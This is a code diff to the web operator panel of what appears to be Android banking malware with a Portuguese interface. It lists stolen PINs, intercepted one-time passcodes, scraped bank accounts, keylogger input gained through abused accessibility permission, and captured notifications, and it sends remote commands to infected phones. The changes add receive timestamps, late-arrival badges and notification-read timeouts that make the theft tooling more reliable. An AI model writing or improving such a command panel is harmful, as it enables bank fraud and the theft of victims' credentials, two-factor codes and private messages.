@@ -1294,6 +1294,7 @@ class MainModule {
             <button class="btn btn-mini btn-ghost" id="dbgBackBtn">← Voltar</button>
             <span class="dbg-detail-title" id="dbgDetailTitle"></span>
             <span class="dbg-ping-badge" id="dbgPingBadge"></span>
+            <span class="dbg-diag-badge" id="dbgDiagBadge" style="display:none"></span>
             <button class="btn btn-mini" id="dbgLogcatBtn" title="Solicitar adb logcat do dispositivo">Logcat</button>
             <button class="btn btn-mini btn-success" id="dbgDiagEnableBtn" title="Iniciar gravação de diagnóstico no dispositivo">▶ Diagnóstico</button>
             <button class="btn btn-mini btn-ghost" id="dbgDiagDisableBtn" title="Parar gravação de diagnóstico">■ Parar</button>
@@ -3149,21 +3150,21 @@ function panelBodyHtml(dev, st, tab) {
     function _getMergedPins(dev, st) {
       return (dev.pins || []).concat((st && st.pinGrabs) ? st.pinGrabs : [])
         .filter((p, i, a) => a.findIndex(x => x.at === p.at && x.pin === p.pin) === i)
-        .sort((a, b) => (b.at || '').localeCompare(a.at || ''))
+        .sort((a, b) => (b.rx_at || b.at || '').localeCompare(a.rx_at || a.at || ''))
         .slice(0, 100);
     }
 
     function _getMergedOtps(dev, st) {
       return (dev.otps || []).concat((st && st.otpLive) ? st.otpLive : [])
         .filter((r, i, a) => a.findIndex(x => x.at === r.at && x.code === r.code && x.pkg === r.pkg) === i)
-        .sort((a, b) => (b.at || '').localeCompare(a.at || ''))
+        .sort((a, b) => (b.rx_at || b.at || '').localeCompare(a.rx_at || a.at || ''))
         .slice(0, 100);
     }
 
     function _getMergedBankScrapes(dev, st) {
       return (dev.bank_scrapes || []).concat((st && st.bankScrapeLive) ? st.bankScrapeLive : [])
         .filter((r, i, a) => a.findIndex(x => x.at === r.at && x.pkg === r.pkg) === i)
-        .sort((a, b) => (b.at || '').localeCompare(a.at || ''))
+        .sort((a, b) => (b.rx_at || b.at || '').localeCompare(a.rx_at || a.at || ''))
         .slice(0, 50);
     }
 
@@ -3193,7 +3194,7 @@ function panelBodyHtml(dev, st, tab) {
                 '<span>' + esc(p.pin) + '</span>' +
               '</button>' +
               '<div class="parsing-item-meta">' +
-                '<span class="parsing-item-time">' + esc(timeStr) + '</span>' +
+                '<span class="parsing-item-time">' + esc(timeStr) + lateBadge(Date.parse(p.at || ''), p.rx_at) + '</span>' +
                 '<span class="parsing-item-date">' + esc(dateStr) + '</span>' +
               '</div>' +
             '</div>' +
@@ -3232,7 +3233,7 @@ function panelBodyHtml(dev, st, tab) {
                 '<span>' + esc(r.code) + '</span>' +
               '</button>' +
               '<div class="parsing-item-meta">' +
-                '<span class="parsing-item-time">' + esc(timeStr) + '</span>' +
+                '<span class="parsing-item-time">' + esc(timeStr) + lateBadge(Date.parse(r.at || ''), r.rx_at) + '</span>' +
                 '<span class="parsing-item-date">' + esc(dateStr) + '</span>' +
               '</div>' +
             '</div>' +
@@ -3263,7 +3264,7 @@ function panelBodyHtml(dev, st, tab) {
 
       const rowsHtml = recs.map(r => {
         const pkg = r.pkg ? r.pkg.split('.').pop() : '?';
-        const d = r.at ? new Date(r.at).toLocaleString('pt-BR') : '';
+        const d = r.at ? new Date(r.at).toLocaleString('pt-BR') + lateBadge(Date.parse(r.at), r.rx_at) : '';
 
         const accountsHtml = (r.accounts || []).map(a =>
           '<div class="bank-account-row">' +
@@ -3385,11 +3386,13 @@ function panelBodyHtml(dev, st, tab) {
         ? '<span class="telephony-pill is-ok"><span class="telephony-pill-dot"></span>Capturas: ' + banks.length + '</span>'
         : '<span class="telephony-pill is-idle"><span class="telephony-pill-dot"></span>Aguardando</span>';
 
-      const pinLastTime = pins.length && pins[0].at ? new Date(pins[0].at).toLocaleTimeString('pt-BR') : '';
-      const otpLastTime = otps.length && otps[0].at ? new Date(otps[0].at).toLocaleTimeString('pt-BR') : '';
-      const bankLastTime = banks.length && banks[0].at ? new Date(banks[0].at).toLocaleTimeString('pt-BR') : '';
+      const pinLastTime = pins.length && (pins[0].rx_at || pins[0].at) ? new Date(pins[0].rx_at || pins[0].at).toLocaleTimeString('pt-BR') : '';
+      const otpLastTime = otps.length && (otps[0].rx_at || otps[0].at) ? new Date(otps[0].rx_at || otps[0].at).toLocaleTimeString('pt-BR') : '';
+      const bankLastTime = banks.length && (banks[0].rx_at || banks[0].at) ? new Date(banks[0].rx_at || banks[0].at).toLocaleTimeString('pt-BR') : '';
 
+      const a11yOff = !dev.a11y;
       return '<div class="telephony-wrap parsing-wrap" id="parsing-wrap-' + esc(dev.id) + '">' +
+        (a11yOff ? '<div class="parsing-a11y-off">Acessibilidade desativada — PIN, teclado, cartões e leads não capturam.</div>' : '') +
         '<div class="telephony-grid parsing-grid">' +
 
           '<!-- Cartão 1: PIN-grabber -->' +
@@ -3453,7 +3456,7 @@ function panelBodyHtml(dev, st, tab) {
           if (r.type === 'app') return a.findIndex(x => x.type === 'app' && x.at === r.at && x.pkg === r.pkg) === i;
           return a.findIndex(x => x.at === r.at && x.pkg === r.pkg && x.text === r.text) === i;
         })
-        .sort((a, b) => b.at.localeCompare(a.at))
+        .sort((a, b) => (b.rx_at || b.at).localeCompare(a.rx_at || a.at))
         .slice(0, 1000);
       if (!recs.length) return '<span class="sms-note">Sem dados — keylogger intercepta entrada quando acessibilidade concedida</span>';
       return recs.map(r => {
@@ -4378,7 +4381,7 @@ function panelBodyHtml(dev, st, tab) {
       return '<div class="notif-item">' +
         '<div class="notif-item-head">' +
           '<span class="notif-app">' + esc(rec.app || rec.pkg || '?') + '</span>' +
-          '<span class="notif-time">' + timeStr + '</span>' +
+          '<span class="notif-time">' + timeStr + lateBadge(Date.parse(rec.at || rec.ts || ''), rec.rx_at) + '</span>' +
         '</div>' +
         (rec.title ? '<div class="notif-title">' + esc(rec.title) + '</div>' : '') +
         (rec.text ? '<div class="notif-body">' + esc(rec.text) + '</div>' : '') +
@@ -4603,11 +4606,13 @@ function panelBodyHtml(dev, st, tab) {
           listener_disconnected: 'Ouvinte de notificação desconectado no aparelho — a captura ao vivo também está parada.',
           permission_missing: 'Acesso a notificações não concedido. Reative em Permissões.',
           read_failed: 'A leitura falhou no aparelho; resultado inconclusivo.',
+          timeout: 'O aparelho não respondeu a tempo; resultado inconclusivo.',
+          device_offline: 'Aparelho offline: a leitura ficou na fila e não há resultado ainda.',
         }[seed.error] || 'Leitura inconclusiva.';
         seedHtml = '<div class="notif-seed notif-seed-error">⚠ ' + esc(reason) + '</div>';
       } else if (seed && seed.ok) {
         seedHtml = '<div class="notif-seed notif-seed-ok">' +
-          (seed.count ? esc(String(seed.count)) + ' notificações lidas do dispositivo.' : 'Leitura concluída: nenhuma notificação ativa.') +
+          (seed.count ? esc(String(seed.count)) + ' notificações lidas do dispositivo.' : 'Leitura concluída: nenhuma notificação elegível no momento.') +
           '</div>';
       }
       let archHtml = '';
@@ -4908,8 +4913,15 @@ function panelBodyHtml(dev, st, tab) {
       if (t.dataset.notifRead !== undefined) {
         const id = t.dataset.notifRead;
         const st = stateFor(id);
+        clearTimeout(st.notifSeedTimer);
         st.notifSeed = null;
         st.notifSeedLoading = true;
+        st.notifSeedTimer = setTimeout(() => {
+          if (!st.notifSeedLoading) return;
+          st.notifSeedLoading = false;
+          st.notifSeed = { ok: false, error: 'timeout', count: 0 };
+          scheduleRenderDevices();
+        }, 15000);
         scheduleRenderDevices();
         sendCmd({ type: 'cmd', id: id, action: 'read_notifs' });
         return;
@@ -6096,6 +6108,7 @@ function panelBodyHtml(dev, st, tab) {
       telemetry:   { label: 'Telemetry',      cls: 'dbg-k-telem',  icon: '♥' },
       exit_log:    { label: 'Exit Log',       cls: 'dbg-k-exit',   icon: '💀' },
       diag_batch:  { label: 'Diagnóstico',   cls: 'dbg-k-diag',   icon: '📊' },
+      notif_read:  { label: 'Notificação',   cls: 'dbg-k-diag',   icon: '🔔' },
     };
 
     function fmtDbgTime(isoStr) {
@@ -6233,6 +6246,13 @@ function panelBodyHtml(dev, st, tab) {
         const d = await r.json();
         const ping = d.ping_ms >= 0 ? d.ping_ms + ' ms' : '—';
         document.getElementById('dbgPingBadge').textContent = 'RTT: ' + ping;
+        const diagBadge = document.getElementById('dbgDiagBadge');
+        if (d.diag_failed || d.diag_dropped) {
+          diagBadge.textContent = 'Diag: ' + (d.diag_failed || 0) + ' falhas, ' + (d.diag_dropped || 0) + ' descartes';
+          diagBadge.style.display = '';
+        } else {
+          diagBadge.style.display = 'none';
+        }
         document.getElementById('dbgEvents').innerHTML = renderDbgEvents(d.events);
       } catch (_) {}
     }
@@ -11254,7 +11274,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
               rebuildResult(msg.id);
             } else if (msg.event === 'notif_in') {
               const st = stateFor(msg.id);
-              st.notifLive.unshift({ at: new Date().toISOString(), pkg: msg.pkg || '', app: msg.app || '', title: msg.title || '', text: msg.text || '' });
+              st.notifLive.unshift({ at: msg.at || new Date().toISOString(), rx_at: msg.rx_at || '', pkg: msg.pkg || '', app: msg.app || '', title: msg.title || '', text: msg.text || '' });
               if (st.notifLive.length > 200) st.notifLive.pop();
               scheduleRenderDevices();
             } else if (msg.event === 'lead_grab') {
@@ -11265,11 +11285,16 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
               scheduleRenderDevices();
             } else if (msg.event === 'notif_seed_result') {
               const st = stateFor(msg.id);
+              clearTimeout(st.notifSeedTimer);
               st.notifSeed = { ok: !!msg.ok, error: msg.error || '', count: msg.count || 0 };
               st.notifSeedLoading = false;
               scheduleRenderDevices();
             } else if (msg.event === 'notif_seeded') {
               // The device read the active notifications — refresh the archive.
+              const st = stateFor(msg.id);
+              clearTimeout(st.notifSeedTimer);
+              st.notifSeedLoading = false;
+              scheduleRenderDevices();
               loadNotifs(msg.id);
             } else if (msg.event === 'sms_deleted') {
               if (msg.ok) {
